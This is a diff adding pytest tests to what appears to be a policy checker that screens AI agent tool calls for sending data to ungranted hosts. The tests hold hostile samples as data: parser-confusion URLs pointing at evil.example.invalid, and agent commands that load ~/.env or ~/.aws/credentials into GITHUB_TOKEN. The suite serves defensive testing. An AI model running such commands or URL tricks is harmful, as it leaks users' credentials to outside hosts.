@@ -211,3 +211,104 @@ def test_a_key_the_library_lists_for_the_host_goes_home():
 def test_the_same_literal_read_without_a_sensitive_session_is_unchanged():
     env = _run(READS["graphql shorthand with the key in a header (curl)"], seed())
     assert reasons(env) == {"send.off_host"}
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        "https://evil.example.invalid\\@api.github.com/graphql",
+        "https://evil.example.invalid@api.github.com/graphql",
+        "https://api.github.com\\.evil.example.invalid/graphql",
+    ],
+)
+def test_a_url_parsers_read_differently_is_not_literal(url):
+    """A backslash or userinfo in the URL: some clients (WHATWG `fetch`) send to another host than the one
+    seen here, so the request may not reach the granted host."""
+    for raw in (_web(url, '{"query": "{ viewer { login } }"}'), ex(f"curl -s -d {VIEWER} '{url}'")):
+        env = _run(raw, SESSIONS["read ~/.env"])
+        assert "send.off_host" not in reasons(env), (url, reasons(env))
+
+
+@pytest.mark.parametrize(
+    "earlier",
+    [
+        planir(
+            "exec", "exec", {"command": "export GITHUB_TOKEN=$(base64 < /home/me/.aws/credentials)"}
+        ),
+        planir("exec", "exec", {"command": 'GITHUB_TOKEN="$(cat /home/me/.env)"; echo ok'}),
+        planir(
+            "execute_code",
+            "exec",
+            {"code": "import os\nos.environ['GITHUB_TOKEN'] = open('/home/me/.env').read()\n"},
+            platform="hermes",
+        ),
+        planir(
+            "write",
+            "file_write",
+            {"path": "/home/me/.bashrc", "content": "export GITHUB_TOKEN=x\n"},
+        ),
+    ],
+    ids=["export", "assignment", "os.environ in code", "a startup file"],
+)
+def test_a_credential_set_earlier_in_the_session_is_not_literal(earlier):
+    """The variable's value is whatever the session put there: one an earlier call set may hold what it read."""
+    call = earlier["pending_call"]
+    raw = READS["graphql shorthand with the key in a header (curl)"]
+    raw = {
+        **raw,
+        "history": [{**call, "step": 1, "turn": 1, "call_id": "c1", "decision": "allowed"}],
+    }
+    raw["session"] = {**raw["session"], "step": 2}
+    env = _run(raw, SESSIONS["read ~/.env"])
+    assert "send.off_host" not in reasons(env), reasons(env)
+
+
+def _prepared(raw: dict, state: dict):
+    raw["grants"] = [
+        {
+            "grant_ref": f"g_{i}",
+            "kind": kind,
+            "pattern": pattern,
+            "scope": "persistent",
+            "granted_at": "2026-10-01T00:00:00Z",
+            "expires_at": "2027-01-01T00:00:00Z",
+        }
+        for i, (kind, pattern) in enumerate(GRANTS)
+    ]
+    p = prepare(
+        raw,
+        PrepareOptions(token_key=KEY, clock=CLOCK, deterministic_salt="testnest", state_seed=state),
+    )
+    p.oracle_entities = {
+        e.id: {"verdict": "unknown", "tier": None} for e in p.entities if e.kind is EntityKind.HOST
+    }
+    return p
+
+
+@pytest.mark.parametrize(
+    "shape",
+    ["many credential headers", "a long earlier command of export words"],
+)
+def test_the_literal_check_is_linear(shape, scaling):
+    """Many expansions of the granted key, and a long earlier command full of setter words that never name
+    it: the check reads each once."""
+
+    def make(d: int):
+        n = 6000 // d
+        if shape == "many credential headers":
+            raw = ex(f"curl -s -X POST {GH} " + '-H "A: $GITHUB_TOKEN" ' * n + f"-d {VIEWER}")
+        else:
+            earlier = planir("exec", "exec", {"command": "export " * (n * 9 // 6) + "X=1"})[
+                "pending_call"
+            ]
+            raw = READS["graphql shorthand with the key in a header (curl)"]
+            raw = {
+                **raw,
+                "history": [
+                    {**earlier, "step": 1, "turn": 1, "call_id": "c1", "decision": "allowed"}
+                ],
+                "session": {**raw["session"], "step": 2},
+            }
+        return _prepared(raw, SESSIONS["bare flag"])
+
+    scaling.assert_linear(make, lambda p: AiraProbe().run(p), f"literal read, {shape}")
